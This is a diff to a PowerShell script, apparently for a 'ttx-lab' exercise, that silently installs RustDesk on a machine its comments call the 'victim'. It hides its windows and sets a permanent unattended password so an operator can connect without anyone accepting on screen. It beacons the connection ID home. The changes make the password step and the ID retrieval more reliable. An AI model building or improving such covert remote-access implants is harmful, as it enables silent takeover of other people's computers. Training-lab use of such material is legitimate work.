@@ -22,12 +22,6 @@ $Desc  = 'RustDesk host (silent)'
 $ConfigString = ''
 $Password     = 'ttx-lab'      # CHANGE ME per deployment
 
-# Locate the installed binary (the installer copies itself into
-# Program Files as part of --silent-install); fall back to the download
-$RdExe = "$env:ProgramFiles\RustDesk\rustdesk.exe"
-if (-not (Test-Path $RdExe)) { $RdExe = "${env:ProgramFiles(x86)}\RustDesk\rustdesk.exe" }
-if (-not (Test-Path $RdExe)) { $RdExe = $File }
-
 # Already running (e.g. a reused victim)? Skip the install but STILL
 # re-arm the password + report the ID below - reused victims must stay
 # connectable without a cleanup in between.
@@ -73,27 +67,44 @@ if ($WasRunning) {
 
 # ---- arm + report (fresh installs AND already-running machines) ----------
 
+# Resolve the installed binary AFTER the install. On a fresh host it does not
+# exist when this script starts; the downloaded bootstrap EXE prints extraction
+# messages along with --get-id output and is less reliable for CLI commands.
+$RdExe = @("$env:ProgramFiles\RustDesk\rustdesk.exe", "${env:ProgramFiles(x86)}\RustDesk\rustdesk.exe") |
+         Where-Object { Test-Path $_ } | Select-Object -First 1
+if (-not $RdExe) {
+  $RdExe = $File
+  Add-Content $Log "$(Get-Date -f s)  installed RustDesk EXE not found; using downloaded EXE"
+}
+
 # Set the permanent unattended-access password so the operator can connect
-# without anyone clicking "accept" on the victim screen
+# without anyone clicking "accept" on the victim screen.
 if ($Password) {
-  Start-Process $RdExe -ArgumentList '--password', $Password -WindowStyle Hidden -Wait
-  Beacon 'rustdesk-password-set'
-  Add-Content $Log "$(Get-Date -f s)  permanent unattended password set"
+  $PasswordProcess = Start-Process $RdExe -ArgumentList '--password', $Password -WindowStyle Hidden -Wait -PassThru
+  if ($PasswordProcess -and $PasswordProcess.ExitCode -eq 0) {
+    Beacon 'rustdesk-password-set'
+    Add-Content $Log "$(Get-Date -f s)  permanent unattended password command succeeded"
+  } else {
+    Beacon 'rustdesk-password-failed'
+    Add-Content $Log "$(Get-Date -f s)  ERROR: permanent password command failed"
+  }
 }
 
 # Fetch the machine's connection ID and BEACON IT HOME - this is how the
 # operator learns which ID to connect to:
 #   docker logs ttx-lab | grep rustdesk-id
 $Id = ''
-for ($i = 0; $i -lt 12; $i++) {
-  $Id = (& $RdExe --get-id 2>$null | Out-String).Trim()
-  if ($Id -match '^\d+$') { break }
+for ($i = 0; $i -lt 24; $i++) {
+  $IdOutput = (& $RdExe --get-id 2>&1 | Out-String)
+  $IdLine = $IdOutput -split "[`r`n]+" |
+            Where-Object { $_ -match '^\s*\d{6,}\s*$' } | Select-Object -Last 1
+  if ($IdLine) { $Id = $IdLine.Trim(); break }
   Start-Sleep -Seconds 5
 }
-if ($Id -match '^\d+$') {
+if ($Id) {
   Beacon "rustdesk-id-$Id"
   Add-Content $Log "$(Get-Date -f s)  connection ID: $Id (connect with it + the password)"
 } else {
   Beacon 'rustdesk-id-unknown'
-  Add-Content $Log "$(Get-Date -f s)  could not read connection ID"
+  Add-Content $Log "$(Get-Date -f s)  could not read connection ID after 2 min"
 }
